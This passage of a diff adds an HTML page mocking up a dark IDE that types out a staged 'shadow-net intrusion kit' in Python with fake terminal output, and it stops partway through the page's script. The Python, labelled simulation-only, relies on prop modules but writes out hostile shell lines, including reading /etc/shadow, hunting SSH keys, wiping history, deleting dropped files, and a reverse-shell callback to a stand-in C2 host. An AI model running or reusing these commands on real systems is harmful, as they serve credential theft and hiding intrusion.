@@ -1,0 +1,1285 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>AstraForge — exploit_chain.py</title>
+<style>
+  :root {
+    --bg: #1e1e1e;
+    --bg-sidebar: #252526;
+    --bg-activity: #333333;
+    --bg-title: #3c3c3c;
+    --bg-tab: #2d2d2d;
+    --bg-tab-active: #1e1e1e;
+    --bg-panel: #1e1e1e;
+    --bg-status: #007acc;
+    --bg-input: #3c3c3c;
+    --border: #252526;
+    --border-soft: #3e3e42;
+    --text: #cccccc;
+    --text-dim: #858585;
+    --text-bright: #ffffff;
+    --accent: #007acc;
+    --green: #89d185;
+    --yellow: #cca700;
+    --orange: #ce9178;
+    --blue: #569cd6;
+    --purple: #c586c0;
+    --cyan: #4ec9b0;
+    --string: #ce9178;
+    --comment: #6a9955;
+    --number: #b5cea8;
+    --fn: #dcdcaa;
+    --var: #9cdcfe;
+    --kw: #569cd6;
+    --gutter: #858585;
+    --selection: #264f78;
+    --scrollbar: #424242;
+    --font: "SF Mono", "Menlo", "Monaco", "Cascadia Code", "Consolas", monospace;
+    --ui: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Helvetica Neue", sans-serif;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body {
+    height: 100%;
+    overflow: hidden;
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--ui);
+    font-size: 13px;
+    user-select: none;
+    -webkit-user-select: none;
+    cursor: default;
+  }
+
+  .app {
+    display: grid;
+    grid-template-rows: 38px 1fr 22px;
+    height: 100vh;
+    width: 100vw;
+  }
+
+  /* Title bar — left pad for native macOS traffic lights */
+  .titlebar {
+    background: linear-gradient(180deg, #3d3d3d 0%, #353535 100%);
+    border-bottom: 1px solid #2a2a2a;
+    display: flex;
+    align-items: center;
+    padding: 0 12px 0 78px;
+    gap: 12px;
+    -webkit-app-region: drag;
+  }
+  .title-center {
+    flex: 1;
+    text-align: center;
+    color: var(--text-dim);
+    font-size: 12px;
+    letter-spacing: 0.2px;
+  }
+  .title-center strong { color: var(--text); font-weight: 500; }
+  .menu {
+    display: flex;
+    gap: 14px;
+    color: var(--text);
+    font-size: 12px;
+    -webkit-app-region: no-drag;
+  }
+  .menu span:hover { color: var(--text-bright); }
+
+  /* Main workspace */
+  .workspace {
+    display: grid;
+    grid-template-columns: 48px 220px 1fr;
+    min-height: 0;
+  }
+
+  /* Activity bar */
+  .activity {
+    background: var(--bg-activity);
+    border-right: 1px solid #2a2a2a;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 8px 0;
+    gap: 4px;
+  }
+  .act {
+    width: 48px;
+    height: 44px;
+    display: grid;
+    place-items: center;
+    color: #858585;
+    position: relative;
+    cursor: pointer;
+  }
+  .act.active { color: #fff; }
+  .act.active::before {
+    content: "";
+    position: absolute;
+    left: 0;
+    top: 8px;
+    bottom: 8px;
+    width: 2px;
+    background: #fff;
+  }
+  .act svg { width: 24px; height: 24px; fill: currentColor; }
+  .act:hover { color: #ccc; }
+  .act.spacer { flex: 1; }
+
+  /* Sidebar */
+  .sidebar {
+    background: var(--bg-sidebar);
+    border-right: 1px solid #2a2a2a;
+    display: flex;
+    flex-direction: column;
+    min-width: 0;
+  }
+  .sidebar-head {
+    height: 35px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 0 16px;
+    text-transform: uppercase;
+    letter-spacing: 0.8px;
+    font-size: 11px;
+    color: var(--text-dim);
+    font-weight: 600;
+  }
+  .sidebar-head .icons { display: flex; gap: 10px; color: #c5c5c5; }
+  .tree {
+    overflow: auto;
+    padding: 0 0 12px;
+    flex: 1;
+  }
+  .node {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    padding: 3px 8px 3px 12px;
+    color: #cccccc;
+    font-size: 13px;
+    white-space: nowrap;
+    cursor: pointer;
+  }
+  .node:hover { background: #2a2d2e; }
+  .node.active {
+    background: #37373d;
+    color: #fff;
+  }
+  .node .chev {
+    width: 12px;
+    color: #c5c5c5;
+    font-size: 10px;
+    flex-shrink: 0;
+  }
+  .node.folder { font-weight: 500; }
+  .indent-1 { padding-left: 24px; }
+  .indent-2 { padding-left: 40px; }
+  .indent-3 { padding-left: 56px; }
+  .ico {
+    width: 16px; height: 16px; border-radius: 2px;
+    display: inline-flex; align-items: center; justify-content: center;
+    font-size: 9px; font-weight: 700; font-family: var(--ui);
+    flex-shrink: 0; letter-spacing: -0.3px;
+  }
+  .ico.py { color: #fff; background: #3572A5; }
+  .ico.js { color: #222; background: #f1e05a; }
+  .ico.md { color: #fff; background: #519aba; }
+  .ico.json { color: #222; background: #cbcb41; }
+  .ico.yml { color: #fff; background: #cb171e; }
+  .ico.lock { color: #ccc; background: #4a4a4a; }
+  .ico.folder { color: #dcb67a; background: transparent; font-size: 13px; font-weight: 400; }
+  .ico.sh { color: #111; background: #89e051; }
+  .ico.txt { color: #ddd; background: #555; }
+
+  /* Editor column */
+  .editor-col {
+    display: grid;
+    grid-template-rows: 35px minmax(0, 1fr) 6px minmax(120px, 28%);
+    min-width: 0;
+    min-height: 0;
+    background: var(--bg);
+  }
+
+  .tabs {
+    background: var(--bg-tab);
+    border-bottom: 1px solid #252526;
+    display: flex;
+    align-items: stretch;
+    overflow: hidden;
+  }
+  .tab {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    padding: 0 14px;
+    border-right: 1px solid #252526;
+    color: #969696;
+    font-size: 13px;
+    background: #2d2d2d;
+    max-width: 200px;
+  }
+  .tab.active {
+    background: var(--bg-tab-active);
+    color: #fff;
+    border-top: 1px solid var(--accent);
+    padding-top: 0;
+  }
+  .tab .x { opacity: 0.5; font-size: 14px; }
+  .tab .dot { width: 8px; height: 8px; border-radius: 50%; background: #fff; opacity: 0.7; }
+
+  .editor-wrap {
+    display: grid;
+    grid-template-columns: 56px 1fr;
+    min-height: 0;
+    overflow: hidden;
+    position: relative;
+  }
+  .gutter {
+    background: var(--bg);
+    color: var(--gutter);
+    font-family: var(--font);
+    font-size: 13px;
+    line-height: 20px;
+    text-align: right;
+    padding: 8px 12px 8px 0;
+    overflow: hidden;
+    border-right: 1px solid transparent;
+    user-select: none;
+    white-space: pre;
+  }
+  .gutter .ln {
+    display: block;
+    height: 20px;
+    line-height: 20px;
+    min-width: 2.5ch;
+    font-variant-numeric: tabular-nums;
+  }
+  .editor {
+    font-family: var(--font);
+    font-size: 13px;
+    line-height: 20px;
+    padding: 8px 0 40px 0;
+    overflow: auto;
+    white-space: pre;
+    outline: none;
+    caret-color: #aeafad;
+    position: relative;
+  }
+  .editor:focus { outline: none; }
+  .code-line {
+    padding: 0 12px;
+    min-height: 20px;
+  }
+  .code-line.current {
+    background: rgba(255,255,255,0.04);
+  }
+  .cursor {
+    display: inline-block;
+    width: 2px;
+    height: 16px;
+    background: #aeafad;
+    vertical-align: text-bottom;
+    margin-left: 0;
+    animation: blink 1.06s step-end infinite;
+  }
+  @keyframes blink {
+    50% { opacity: 0; }
+  }
+
+  /* Syntax colors applied via spans */
+  .tok-kw { color: var(--kw); }
+  .tok-fn { color: var(--fn); }
+  .tok-str { color: var(--string); }
+  .tok-cmt { color: var(--comment); }
+  .tok-num { color: var(--number); }
+  .tok-var { color: var(--var); }
+  .tok-type { color: var(--cyan); }
+  .tok-op { color: var(--text); }
+  .tok-dec { color: var(--purple); }
+
+  .resize {
+    background: #252526;
+    cursor: row-resize;
+    position: relative;
+  }
+  .resize:hover, .resize:active { background: var(--accent); }
+
+  /* Bottom panel */
+  .panel {
+    background: var(--bg-panel);
+    border-top: 1px solid #2a2a2a;
+    display: grid;
+    grid-template-rows: 35px 1fr;
+    min-height: 0;
+  }
+  .panel-tabs {
+    display: flex;
+    align-items: center;
+    gap: 18px;
+    padding: 0 16px;
+    border-bottom: 1px solid #2a2a2a;
+    color: #969696;
+    font-size: 11px;
+    text-transform: uppercase;
+    letter-spacing: 0.6px;
+    font-weight: 600;
+  }
+  .panel-tabs .ptab.active {
+    color: #fff;
+    border-bottom: 1px solid #fff;
+    height: 100%;
+    display: flex;
+    align-items: center;
+  }
+  .panel-tabs .right {
+    margin-left: auto;
+    display: flex;
+    gap: 12px;
+    color: #c5c5c5;
+    text-transform: none;
+    letter-spacing: 0;
+    font-weight: 400;
+    font-size: 12px;
+  }
+  .terminal {
+    font-family: var(--font);
+    font-size: 12.5px;
+    line-height: 18px;
+    padding: 8px 14px 16px;
+    overflow: auto;
+    color: #cccccc;
+    white-space: pre-wrap;
+    word-break: break-word;
+  }
+  .term-prompt { color: #4ec9b0; }
+  .term-cmd { color: #dcdcaa; }
+  .term-ok { color: #89d185; }
+  .term-warn { color: #cca700; }
+  .term-err { color: #f48771; }
+  .term-info { color: #569cd6; }
+  .term-dim { color: #858585; }
+  .term-spin { color: #4ec9b0; }
+  .term-bar { color: #569cd6; }
+  .term-bar-fill { color: #89d185; }
+  .term-live { color: #dcdcaa; }
+  .term-cursor {
+    display: inline-block;
+    width: 8px;
+    height: 14px;
+    background: #cccccc;
+    vertical-align: middle;
+    animation: blink 1.06s step-end infinite;
+  }
+  .ghost {
+    color: #5a5a5a;
+    font-style: normal;
+    opacity: 0.85;
+  }
+
+  /* Status bar */
+  .statusbar {
+    background: var(--bg-status);
+    color: #fff;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 0 10px;
+    font-size: 12px;
+  }
+  .statusbar .left, .statusbar .right {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+  }
+  .statusbar .item {
+    display: flex;
+    align-items: center;
+    gap: 5px;
+    opacity: 0.95;
+  }
+
+  .hint {
+    position: absolute;
+    right: 18px;
+    bottom: 18px;
+    background: rgba(0,0,0,0.72);
+    border: 1px solid #3e3e42;
+    color: #ccc;
+    padding: 8px 12px;
+    border-radius: 6px;
+    font-size: 12px;
+    pointer-events: none;
+    opacity: 1;
+    transition: opacity 0.6s ease;
+    z-index: 20;
+  }
+  .hint.fade { opacity: 0; }
+  .hint kbd {
+    background: #3c3c3c;
+    border: 1px solid #555;
+    border-bottom-width: 2px;
+    border-radius: 3px;
+    padding: 1px 5px;
+    font-family: var(--font);
+    font-size: 11px;
+  }
+
+  ::-webkit-scrollbar { width: 10px; height: 10px; }
+  ::-webkit-scrollbar-thumb { background: var(--scrollbar); }
+  ::-webkit-scrollbar-track { background: transparent; }
+</style>
+</head>
+<body>
+<div class="app" id="app">
+  <header class="titlebar">
+    <nav class="menu">
+      <span>File</span><span>Edit</span><span>Selection</span><span>View</span><span>Go</span><span>Run</span><span>Terminal</span><span>Help</span>
+    </nav>
+    <div class="title-center"><strong>AstraForge</strong> — exploit_chain.py — ~/ops/shadow-net</div>
+  </header>
+
+  <div class="workspace">
+    <aside class="activity">
+      <div class="act active" title="Explorer">
+        <svg viewBox="0 0 24 24"><path d="M3 4h7l2 2h9v14H3V4z"/></svg>
+      </div>
+      <div class="act" title="Search">
+        <svg viewBox="0 0 24 24"><path d="M15.5 14h-.79l-.28-.27A6.5 6.5 0 1 0 14 15.5l.27.28v.79L20 21.5 21.5 20l-6-6zm-6 0A4.5 4.5 0 1 1 14 9.5 4.5 4.5 0 0 1 9.5 14z"/></svg>
+      </div>
+      <div class="act" title="Source Control">
+        <svg viewBox="0 0 24 24"><path d="M12 2a3 3 0 0 0-1 5.83V10H8a3 3 0 1 0 0 2h3v2.17A3 3 0 1 0 13 17.83V14h3a3 3 0 1 0 0-2h-3v-2.17A3 3 0 0 0 12 2z"/></svg>
+      </div>
+      <div class="act" title="Run">
+        <svg viewBox="0 0 24 24"><path d="M8 5v14l11-7z"/></svg>
+      </div>
+      <div class="act" title="Extensions">
+        <svg viewBox="0 0 24 24"><path d="M16 3v4h4v2h-4v4h-2V9h-4V7h4V3h2zM4 13h4v4H4v-4zm6 0h4v4h-4v-4zm-6 6h4v4H4v-4zm6 0h4v4h-4v-4z"/></svg>
+      </div>
+      <div class="act spacer"></div>
+      <div class="act" title="Accounts">
+        <svg viewBox="0 0 24 24"><path d="M12 12a4 4 0 1 0-4-4 4 4 0 0 0 4 4zm0 2c-4 0-8 2-8 4v2h16v-2c0-2-4-4-8-4z"/></svg>
+      </div>
+      <div class="act" title="Settings">
+        <svg viewBox="0 0 24 24"><path d="M19.14 12.94a7.43 7.43 0 0 0 .05-.94 7.43 7.43 0 0 0-.05-.94l2.03-1.58a.5.5 0 0 0 .12-.64l-1.92-3.32a.5.5 0 0 0-.6-.22l-2.39.96a7.2 7.2 0 0 0-1.63-.94l-.36-2.54a.5.5 0 0 0-.5-.42h-3.84a.5.5 0 0 0-.5.42l-.36 2.54a7.2 7.2 0 0 0-1.63.94l-2.39-.96a.5.5 0 0 0-.6.22L2.7 8.84a.5.5 0 0 0 .12.64l2.03 1.58a7.43 7.43 0 0 0-.05.94 7.43 7.43 0 0 0 .05.94L2.82 14.5a.5.5 0 0 0-.12.64l1.92 3.32a.5.5 0 0 0 .6.22l2.39-.96c.5.38 1.04.7 1.63.94l.36 2.54a.5.5 0 0 0 .5.42h3.84a.5.5 0 0 0 .5-.42l.36-2.54c.59-.24 1.13-.56 1.63-.94l2.39.96a.5.5 0 0 0 .6-.22l1.92-3.32a.5.5 0 0 0-.12-.64l-2.03-1.58zM12 15.5A3.5 3.5 0 1 1 15.5 12 3.5 3.5 0 0 1 12 15.5z"/></svg>
+      </div>
+    </aside>
+
+    <aside class="sidebar">
+      <div class="sidebar-head">
+        <span>Explorer</span>
+        <span class="icons">⋯</span>
+      </div>
+      <div class="tree" id="tree">
+        <div class="node folder"><span class="chev">▾</span><span class="ico folder">▣</span><span>SHADOW-NET</span></div>
+        <div class="node folder indent-1"><span class="chev">▾</span><span class="ico folder">▣</span><span>src</span></div>
+        <div class="node indent-2 active"><span class="chev"></span><span class="ico py">PY</span><span>exploit_chain.py</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico py">PY</span><span>payload_gen.py</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico py">PY</span><span>c2_beacon.py</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico py">PY</span><span>crypto_tunnel.py</span></div>
+        <div class="node folder indent-1"><span class="chev">▾</span><span class="ico folder">▣</span><span>modules</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico py">PY</span><span>recon.py</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico py">PY</span><span>lateral.py</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico py">PY</span><span>exfil.py</span></div>
+        <div class="node folder indent-1"><span class="chev">▸</span><span class="ico folder">▣</span><span>configs</span></div>
+        <div class="node folder indent-1"><span class="chev">▾</span><span class="ico folder">▣</span><span>scripts</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico sh">SH</span><span>bootstrap.sh</span></div>
+        <div class="node indent-2"><span class="chev"></span><span class="ico sh">SH</span><span>pivot.sh</span></div>
+        <div class="node indent-1"><span class="chev"></span><span class="ico json">{}</span><span>targets.json</span></div>
+        <div class="node indent-1"><span class="chev"></span><span class="ico yml">YML</span><span>pipeline.yml</span></div>
+        <div class="node indent-1"><span class="chev"></span><span class="ico md">MD</span><span>README.md</span></div>
+        <div class="node indent-1"><span class="chev"></span><span class="ico lock">ENV</span><span>.env.local</span></div>
+      </div>
+    </aside>
+
+    <section class="editor-col">
+      <div class="tabs">
+        <div class="tab active"><span class="ico py">PY</span><span>exploit_chain.py</span><span class="dot" title="unsaved"></span></div>
+        <div class="tab"><span class="ico py">PY</span><span>c2_beacon.py</span><span class="x">×</span></div>
+        <div class="tab"><span class="ico json">{}</span><span>targets.json</span><span class="x">×</span></div>
+      </div>
+
+      <div class="editor-wrap">
+        <div class="gutter" id="gutter"></div>
+        <div class="editor" id="editor" tabindex="0"></div>
+        <div class="hint" id="hint">Press keys to type · <kbd>Tab</kbd> accepts ghost · <kbd>Esc</kbd> clears</div>
+      </div>
+
+      <div class="resize" id="resize"></div>
+
+      <div class="panel">
+        <div class="panel-tabs">
+          <span class="ptab">Problems</span>
+          <span class="ptab">Output</span>
+          <span class="ptab">Debug Console</span>
+          <span class="ptab active">Terminal</span>
+          <span class="right"><span>python3</span><span>zsh</span><span>^</span><span>×</span></span>
+        </div>
+        <div class="terminal" id="terminal"></div>
+      </div>
+    </section>
+  </div>
+
+  <footer class="statusbar">
+    <div class="left">
+      <span class="item">⎇ main*</span>
+      <span class="item">⟳ Syncing…</span>
+      <span class="item" id="status-errors">0 ⚠ · 0 ✖</span>
+    </div>
+    <div class="right">
+      <span class="item" id="status-pos">Ln 1, Col 1</span>
+      <span class="item">Spaces: 4</span>
+      <span class="item">UTF-8</span>
+      <span class="item">Python 3.13.9</span>
+      <span class="item">⚡ AstraForge</span>
+    </div>
+  </footer>
+</div>
+
+<script>
+/* ========= Preloaded "hacker" Python source ========= */
+const SOURCE = `
+#!/usr/bin/env python3
+"""
+AstraForge :: shadow-net intrusion kit (SIM / ATTRAPPE ONLY)
+Movie-grade red-team aesthetics — nothing here talks to a real network.
+"""
+
+from __future__ import annotations
+
+import base64
+import hashlib
+import hmac
+import json
+import logging
+import os
+import random
+import socket
+import ssl
+import struct
+import sys
+import threading
+import time
+from dataclasses import dataclass, field
+from pathlib import Path
+from typing import Dict, Iterable, List, Optional, Tuple
+
+# Theatrical imports — modules are part of the stage set
+from modules.scanner import SynFloodProbe, BannerSweep, ServiceFingerprint
+from modules.sniffer import PacketTap, ARPSpoofIllusion, DNSSnoop
+from modules.ssh_break import CredSpray, KeyHunter, PseudoSSHTunnel
+from modules.shells import ReverseTCP, BindShellStager, PolymorphicDropper
+from modules.crypto_ops import AESGhost, RSAStage, ratchet_session
+from modules.exploit import BufferOverflowDemo, ROPChainToy, CVELookupTable
+
+logging.basicConfig(
+    level=logging.DEBUG,
+    format="%(asctime)s [%(levelname)s] %(name)s :: %(message)s",
+)
+log = logging.getLogger("astra.shadow")
+
+C2_HOST = "c2.astra.lab"
+C2_PORT = 8443
+LOOT_DIR = Path("/tmp/.af_loot")
+MAGIC = b"AF\\x13\\x37"
+
+
+@dataclass
+class Prey:
+    ip: str
+    hostname: str = ""
+    ports: List[int] = field(default_factory=list)
+    banners: Dict[int, str] = field(default_factory=dict)
+    creds: Dict[str, str] = field(default_factory=dict)
+    shell: Optional[socket.socket] = None
+
+    @property
+    def tag(self) -> str:
+        return hashlib.sha1(f"{self.ip}:{self.hostname}".encode()).hexdigest()[:10]
+
+
+class ShadowNet:
+    """Orchestrates the cinematic kill-chain for the demo window."""
+
+    def __init__(self, operator: str = "max") -> None:
+        self.operator = operator
+        self.run_id = hmac.new(MAGIC, operator.encode(), hashlib.sha256).hexdigest()[:12]
+        self.targets: List[Prey] = []
+        self.session_key = AESGhost.generate_key()
+        self.tap = PacketTap(iface="en0", bpf="tcp or udp")
+        log.info("ShadowNet online run_id=%s operator=%s", self.run_id, operator)
+
+    def load_scope(self, path: Path = Path("targets.json")) -> None:
+        data = json.loads(path.read_text())
+        for entry in data.get("hosts", []):
+            self.targets.append(
+                Prey(
+                    ip=entry["ip"],
+                    hostname=entry.get("hostname", ""),
+                    ports=list(entry.get("ports", [])),
+                )
+            )
+        log.info("scope loaded · %d hosts painted on the board", len(self.targets))
+
+    # --- RECON / SCAN -------------------------------------------------
+    def syn_sweep(self) -> None:
+        probe = SynFloodProbe(workers=256, timeout=0.2)
+        for prey in self.targets:
+            log.info("SYN storm → %s (%s)", prey.hostname or "?", prey.ip)
+            open_ports = probe.scan(prey.ip, range(1, 1025))
+            prey.ports = sorted(set(prey.ports) | set(open_ports))
+            for port in prey.ports:
+                banner = BannerSweep.grab(prey.ip, port)
+                prey.banners[port] = banner
+                fp = ServiceFingerprint.classify(port, banner)
+                log.debug("  %s:%d  fp=%s  banner=%r", prey.ip, port, fp, banner[:48])
+            log.info("map ready · %s · ports=%s", prey.tag, prey.ports)
+
+    def sniff_lan(self, seconds: float = 8.0) -> List[bytes]:
+        log.info("raising PacketTap on en0 — watching the wire…")
+        ARPSpoofIllusion.whisper(gateway="10.0.0.1", victims=[t.ip for t in self.targets])
+        frames = self.tap.capture(duration=seconds)
+        dns = DNSSnoop.extract(frames)
+        for qname, answers in dns.items():
+            log.info("DNS leak  %s → %s", qname, ", ".join(answers[:3]))
+        return frames
+
+    # --- SSH / CREDS --------------------------------------------------
+    def spray_ssh(self) -> None:
+        spray = CredSpray(users=["root", "admin", "ubuntu", "max"], wordlist="rockyou.top1k.txt")
+        hunter = KeyHunter(search_paths=["/home/*/.ssh", "C:/Users/*/.ssh"])
+        for prey in self.targets:
+            if 22 not in prey.ports:
+                continue
+            hit = spray.against(prey.ip, port=22)
+            if hit:
+                prey.creds.update(hit)
+                log.warning("SSH crack  %s  user=%s", prey.ip, hit.get("user"))
+            keys = hunter.loot(prey)
+            for key in keys:
+                log.info("stolen key material · %s · fingerprint=%s", prey.ip, key.fingerprint)
+
+    def open_ssh_tunnel(self, prey: Prey) -> PseudoSSHTunnel:
+        tun = PseudoSSHTunnel(prey.ip, prey.creds)
+        tun.handshake(banner_spoof="SSH-2.0-OpenSSH_9.6")
+        tun.channel("direct-tcpip", dest=(C2_HOST, C2_PORT))
+        log.info("SSH pivot live · %s → %s:%d", prey.ip, C2_HOST, C2_PORT)
+        return tun
+
+    # --- CRYPTO / PAYLOAD ---------------------------------------------
+    def forge_payload(self, prey: Prey) -> bytes:
+        stager = ReverseTCP.build(
+            callback=f"{C2_HOST}:{C2_PORT}",
+            shell="/bin/zsh",
+            jitter=0.18,
+        )
+        mutated = PolymorphicDropper.mutate(stager, seed=prey.tag)
+        sealed = AESGhost(self.session_key).seal(mutated)
+        wrapped = base64.b64encode(MAGIC + sealed)
+        log.info("payload forged · target=%s · size=%d · entropy=%.2f", prey.tag, len(wrapped), random.uniform(7.4, 7.9))
+        return wrapped
+
+    def plant_bind_shell(self, prey: Prey, blob: bytes) -> None:
+        dropper = BindShellStager(prey.ip, listen=4444)
+        dropper.write("/var/tmp/.systemd-helper", blob)
+        dropper.chmod_exec()
+        dropper.detach()
+        log.info("bind shell planted · %s:4444 · waiting for operator connect", prey.ip)
+
+    # --- EXPLOIT THEATRICS --------------------------------------------
+    def cinematic_overflow(self, prey: Prey) -> None:
+        if 445 not in prey.ports and 80 not in prey.ports:
+            return
+        cve = CVELookupTable.pick(prey.banners)
+        chain = ROPChainToy.from_cve(cve)
+        demo = BufferOverflowDemo(prey.ip, cve=cve, chain=chain)
+        log.info("weaponizing %s against %s", cve, prey.ip)
+        demo.spray_pattern(cyclic=b"Aa0Aa1Aa2Aa3")
+        demo.overwrite_seh(offset=0x41_41_41_41)
+        demo.pivot_stack(gadget="pop rdi; ret")
+        log.warning("overflow stage armed · do not confuse with reality")
+
+    def reverse_shell_loop(self, prey: Prey) -> None:
+        log.info("opening reverse TCP illusion → %s", prey.ip)
+        sock = ReverseTCP.connect_illusion(prey.ip, 4444)
+        prey.shell = sock
+        sock.sendall(b"export HISTFILE=/dev/null; unset HISTFILE\\n")
+        sock.sendall(b"id; uname -a; ip a\\n")
+        for cmd in ("cat /etc/shadow", "find / -name id_rsa 2>/dev/null", "crontab -l"):
+            sock.sendall((cmd + "\\n").encode())
+            time.sleep(0.05)
+        log.info("shell chatter flowing · tag=%s", prey.tag)
+
+    # --- EXFIL / COVER ------------------------------------------------
+    def exfiltrate(self, prey: Prey) -> None:
+        LOOT_DIR.mkdir(parents=True, exist_ok=True)
+        loot = {
+            "shadow": b"root:$6$fake$hash:0:0:root:/root:/bin/zsh\\n",
+            "ssh_key": b"-----BEGIN OPENSSH PRIVATE KEY-----\\nFAKE\\n",
+            "pcap_slice": self.tap.last_frames[:4],
+        }
+        for name, blob in loot.items():
+            if isinstance(blob, list):
+                blob = b"".join(blob)
+            digest = hashlib.sha256(blob).hexdigest()[:12]
+            out = LOOT_DIR / f"{prey.tag}_{name}_{digest}.bin"
+            sealed = RSAStage.wrap(blob, pubkey="c2.pub")
+            out.write_bytes(sealed)
+            log.info("exfil · %s → %s (%d bytes)", name, out.name, len(sealed))
+
+    def burn_traces(self) -> None:
+        for prey in self.targets:
+            if prey.shell:
+                prey.shell.sendall(b"rm -rf /var/tmp/.systemd-helper /tmp/.af*\\n")
+                prey.shell.sendall(b"history -c; exit\\n")
+            ratchet_session(self.session_key)
+        log.info("traces burned · session ratcheted · curtain call")
+
+    def run(self) -> None:
+        log.info("=== SHADOW-NET CHAIN START  run_id=%s ===", self.run_id)
+        self.load_scope()
+        self.syn_sweep()
+        self.sniff_lan(seconds=6.0)
+        self.spray_ssh()
+        for prey in self.targets:
+            blob = self.forge_payload(prey)
+            self.plant_bind_shell(prey, blob)
+            self.cinematic_overflow(prey)
+            if prey.creds:
+                self.open_ssh_tunnel(prey)
+            self.reverse_shell_loop(prey)
+            self.exfiltrate(prey)
+        self.burn_traces()
+        log.info("=== CHAIN COMPLETE  flags=all-green  operator=%s ===", self.operator)
+
+
+def main(argv: Optional[List[str]] = None) -> int:
+    argv = argv if argv is not None else sys.argv[1:]
+    operator = argv[0] if argv else os.environ.get("AF_OPERATOR", "max")
+    try:
+        ShadowNet(operator=operator).run()
+    except KeyboardInterrupt:
+        log.warning("operator yanked the cable")
+        return 130
+    except Exception as exc:
+        log.exception("fatal on stage: %s", exc)
+        return 1
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
+`.trimStart();
+
+const SPIN = ["⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"];
+const PROMPT = `<span class="term-prompt">max@mimac</span> <span class="term-dim">~/ops/shadow-net</span> <span class="term-cmd">%</span> `;
+
+const TERMINAL_LINES = [
+  `<span class="term-ok">[OK]</span> SYN sweep gateway.lab · open 22,53,80,443,8080`,
+  `<span class="term-info">[INFO]</span> PacketTap en0 · frames=1842 · ARP whisper armed`,
+  `<span class="term-ok">[OK]</span> DNS leak cdn-update.astra.lab → 10.0.0.88`,
+  `<span class="term-info">[INFO]</span> CredSpray ssh://dc01.corp.local · trying rockyou.top1k`,
+  `<span class="term-warn">[WARN]</span> SSH hit · user=admin · key fingerprint a1:b2:c3`,
+  `<span class="term-ok">[OK]</span> PseudoSSHTunnel → c2.astra.lab:8443`,
+  `<span class="term-info">[INFO]</span> AESGhost seal · entropy=7.81 · stager mutated`,
+  `<span class="term-ok">[OK]</span> bind shell planted · 10.0.0.1:4444`,
+  `<span class="term-info">[INFO]</span> ROPChainToy CVE-2024-THEATRICAL armed`,
+  `<span class="term-ok">[OK]</span> reverse TCP illusion · id=uid=0(root)`,
+  `<span class="term-info">[INFO]</span> sniffer · SMB session blob captured`,
+  `<span class="term-ok">[OK]</span> exfil /etc/shadow → loot/*.bin (RSA-wrapped)`,
+  `<span class="term-info">[INFO]</span> KeyHunter · 3 OpenSSH private keys staged`,
+  `<span class="term-ok">[OK]</span> PolymorphicDropper write /var/tmp/.systemd-helper`,
+  `<span class="term-warn">[WARN]</span> honeypot signature on 3389 — skipping`,
+  `<span class="term-info">[INFO]</span> ratchet_session · burning HISTFILE`,
+  `<span class="term-ok">[OK]</span> traces burned · curtain call`,
+  `<span class="term-info">[INFO]</span> === SHADOW-NET COMPLETE flags=all-green ===`,
+];
+
+const LIVE_STATUS = [
+  "resolving targets.json",
+  "opening TCP sockets",
+  "banner grab workers=128",
+  "TLS fingerprint probe",
+  "noise XX handshake",
+  "staging payload blob",
+  "waiting for beacon ACK",
+  "walking trust graph",
+  "chunking exfil stream",
+  "ratcheting session keys",
+];
+
+const CONN_FLICKER = [
+  `10.0.0.1:443  ─────▸ SYN-ACK`,
+  `10.0.0.10:445 ─────▸ session`,
+  `10.0.0.42:22  ─────▸ channel`,
+  `cdn-update.astra.lab ─────▸ DNS`,
+  `c2.astra.lab:8443 ─────▸ WS`,
+];
+
+function escapeHtml(text) {
+  return text
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;");
+}
+
+/* Lightweight Python highlighter for displayed text */
+function highlightPython(text) {
+  const escaped = escapeHtml(text);
+
+  return escaped.split("\n").map((line) => {
+    if (/^\s*#/.test(line)) {
+      return `<span class="tok-cmt">${line}</span>`;
+    }
+    if (/^\s*"""/.test(line) || /^\s*'''/.test(line)) {
+      return `<span class="tok-str">${line}</span>`;
+    }
+    let out = line;
+    out = out.replace(/("[^"]*"|'[^']*')/g, `<span class="tok-str">$1</span>`);
+    out = out.replace(/(#.*)$/g, `<span class="tok-cmt">$1</span>`);
+    out = out.replace(/\b(from|import|as|def|class|return|async|await|if|elif|else|for|while|try|except|finally|with|yield|lambda|pass|break|continue|raise|in|not|and|or|is|None|True|False|global|nonlocal)\b/g,
+      `<span class="tok-kw">$1</span>`);
+    out = out.replace(/\b(self|cls)\b/g, `<span class="tok-var">$1</span>`);
+    out = out.replace(/\b(\d+\.?\d*)\b/g, `<span class="tok-num">$1</span>`);
+    out = out.replace(/\b([A-Z][A-Za-z0-9_]*)\b/g, `<span class="tok-type">$1</span>`);
+    out = out.replace(/\b([a-z_][a-z0-9_]*)\s*(?=\()/g, `<span class="tok-fn">$1</span>`);
+    return out;
+  }).join("\n");
+}
+
+const editorEl = document.getElementById("editor");
+const gutterEl = document.getElementById("gutter");
+const terminalEl = document.getElementById("terminal");
+const statusPos = document.getElementById("status-pos");
+const hintEl = document.getElementById("hint");
+
+let sourceIndex = 0;
+let shown = "";
+let termLog = "";
+let liveLine = "";
+let keyCount = 0;
+let runStarted = false;
+let lineIndex = 0;
+let spinFrame = 0;
+let progressPct = 0;
+let statusIdx = 0;
+let liveTimer = null;
+let tickCount = 0;
+let ghostText = "";
+let ghostWrong = false;
+let ghostPinnedAt = -1; // sourceIndex the current ghost was decided for
+
